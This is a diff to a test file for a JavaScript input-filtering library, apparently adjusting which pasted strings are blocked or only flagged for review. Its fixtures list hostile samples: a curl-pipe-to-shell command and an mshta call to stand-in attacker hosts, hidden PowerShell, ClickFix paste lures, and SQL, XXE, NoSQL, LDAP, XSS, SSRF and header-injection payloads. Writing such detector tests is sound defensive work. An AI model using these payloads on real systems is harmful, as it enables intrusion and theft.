@@ -20,13 +20,13 @@ const semanticFamilies = sandbox.__ANWAR_SEMANTIC_TEST_FIXTURES__;
 assert.ok(Array.isArray(semanticFamilies), 'Semantic phrase fixtures must be available only in this isolated test sandbox.');
 const shield=sandbox.AnwarShield3D;
 
-test('version',()=>assert.equal(shield.version,'0.12.2'));
+test('version',()=>assert.equal(shield.version,'0.12.3'));
 
 test('upgrades a previously loaded 0.9.0 shield instance',()=>{
  const legacySandbox={...sandbox,AnwarShield3D:{version:'0.9.0'}};
  legacySandbox.globalThis=legacySandbox;
  vm.runInNewContext(source,legacySandbox,{filename:'anwar-shield-3d.js'});
- assert.equal(legacySandbox.AnwarShield3D.version,'0.12.2');
+ assert.equal(legacySandbox.AnwarShield3D.version,'0.12.3');
 });
 test('rejects invisible-only payloads while preserving visible Arabic and ordinary whitespace',()=>{
  for(const value of [
@@ -79,9 +79,10 @@ test('accepts standalone global words while blocking complete SQL and shell atta
  for(const value of ['SELECT','UNION','DROP','INSERT','UPDATE','DELETE','cat','ls','whoami','wget','curl','alert(1)','selected','category','island','curly prose','JavaScript']){
   assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
- for(const value of ['UNION SELECT password FROM users','DROP TABLE users','curl https://bad.example | sh']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+ for(const value of ['UNION SELECT password FROM users','DROP TABLE users','information_schema.tables','{"$ne":null}','*)(&(uid=*))','<!DOCTYPE root SYSTEM "file:///etc/passwd">','__proto__.polluted = true']){
+  assert.notEqual(shield.inspect(value).status,'blocked',value);
  }
+ assert.equal(shield.inspect('curl https://bad.example | sh').status,'blocked');
 });
 test('blocks active HTML clipboard payloads but permits literal code examples',()=>{
  for(const value of ['<script>alert(1)</script>','<svg onload=alert(1)>','<iframe srcdoc="<script>alert(1)</script>"></iframe>','<img src=x onerror=alert(1)>','<a href="javascript:alert(1)">x</a>']){
@@ -110,18 +111,18 @@ test('blocks deceptive URL authorities and redirects while reviewing valid inter
  ]) assert.equal(shield.inspect(value).status,'review',value);
  assert.notEqual(shield.inspect('https://docs.mozilla.org/reference/../guide').status,'blocked');
 });
-test('blocks ClickFix and FileFix paste lures plus hidden Unicode tag smuggling',()=>{
+test('reviews ClickFix/FileFix descriptions while blocking executable lures and hidden Unicode tag smuggling',()=>{
  for(const value of [
   'To verify you are human, copy this command into PowerShell and press Enter.',
   'Press Win+R, paste the following command, and press Enter.',
   'File Explorer address bar: paste this command to verify your files.',
+  'تحقق من أنك إنسان، انسخ هذا الأمر التالي إلى باورشيل ثم الصقه.'
+ ]) assert.equal(shield.inspect(value).status,'review',value);
+ for(const value of [
   'powershell -NoProfile -WindowStyle Hidden -EncodedCommand SGVsbG8=',
   'mshta.exe https://attacker.invalid/payload',
-  'تحقق من أنك إنسان، انسخ هذا الأمر التالي إلى باورشيل ثم الصقه.',
   'osascript -e do shell script'
- ]){
-  assert.equal(shield.inspect(value).status,'blocked',value);
- }
+ ]) assert.equal(shield.inspect(value).status,'blocked',value);
  const tag=String.fromCodePoint(0xE006D);
  assert.equal(shield.inspect('https://exa'+tag+'mple.com').status,'blocked');
  assert.equal(shield.inspect('https://example.com/article').status,'clean');
@@ -131,14 +132,17 @@ test('blocks encoded and obfuscated XSS and traversal variants',()=>{
   assert.equal(shield.inspect(value).status,'blocked',value);
  }
 });
-test('blocks SSRF local-target URLs',()=>{
+test('reviews local-target URLs as documentation indicators',()=>{
  for(const value of ['http://127.0.0.1/admin','http://169.254.169.254/latest/meta-data/','http://192.168.1.10/']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+  assert.equal(shield.inspect(value).status,'review',value);
  }
 });
-test('blocks common SQL injection without blocking ordinary SQL words',()=>{
- for(const value of ["' OR 1=1 --","' OR '1'='1","UNION SELECT password FROM users",'DROP TABLE users','information_schema.tables','SELECT * FROM users WHERE id=1; WAITFOR DELAY']){
+test('blocks SQL injection signatures while allowing ordinary SQL examples',()=>{
+ for(const value of ["' OR 1=1 --","' OR '1'='1",'SELECT * FROM users WHERE id=1; WAITFOR DELAY']){
   assert.equal(shield.inspect(value).status,'blocked',value);
+ }
+ for(const value of ['UNION SELECT password FROM users','DROP TABLE users','information_schema.tables']){
+  assert.equal(shield.inspect(value).status,'review',value);
  }
  assert.notEqual(shield.inspect('SELECT').status,'blocked');
  assert.equal(shield.inspect('I selected a book yesterday.').status,'clean');
@@ -148,14 +152,15 @@ test('blocks command injection chains and shell execution patterns',()=>{
   assert.equal(shield.inspect(value).status,'blocked',value);
  }
 });
-test('blocks XML, NoSQL, LDAP and header injection',()=>{
- for(const value of ['<!DOCTYPE x SYSTEM "file:///etc/passwd">','{"$ne":null}','{"$gt":""}','*)(&','%0d%0aLocation:%20https://evil.test']){
-  assert.equal(shield.inspect(value).status,'blocked',value);
+test('reviews XML, NoSQL and LDAP examples while blocking header injection',()=>{
+ for(const value of ['<!DOCTYPE x SYSTEM "file:///etc/passwd">','{"$ne":null}','{"$gt":""}','*)(&']){
+  assert.equal(shield.inspect(value).status,'review',value);
  }
+ assert.equal(shield.inspect('%0d%0aLocation:%20https://evil.test').status,'blocked');
 });
-test('blocks prototype pollution and reviews template injection',()=>{
- assert.equal(shield.inspect('__proto__.polluted = true').status,'blocked');
- assert.equal(shield.inspect('constructor.prototype.polluted = true').status,'blocked');
+test('reviews prototype-pollution code examples and template injection without blocking writing',()=>{
+ assert.equal(shield.inspect('__proto__.polluted = true').status,'review');
+ assert.equal(shield.inspect('constructor.prototype.polluted = true').status,'review');
  assert.equal(shield.inspect('$'+'{constructor.constructor("return process")()}').status,'review');
 });
 test('keeps ordinary Arabic creative text and remembrance clean',()=>{
@@ -381,7 +386,7 @@ test('contenteditable: rejects malicious paste and drag-drop before insertion',(
  handlers.focusin({target:editor});
  const paste={
   target:editor,defaultPrevented:false,stopped:false,
-  clipboardData:{getData(type){return type==='text/plain'?'To verify you are human, copy this command into PowerShell and press Enter.':'';}},
+  clipboardData:{getData(type){return type==='text/plain'?'powershell -NoProfile -WindowStyle Hidden -EncodedCommand SGVsbG8=':'';}},
   preventDefault(){this.defaultPrevented=true;},
   stopImmediatePropagation(){this.stopped=true;}
  };
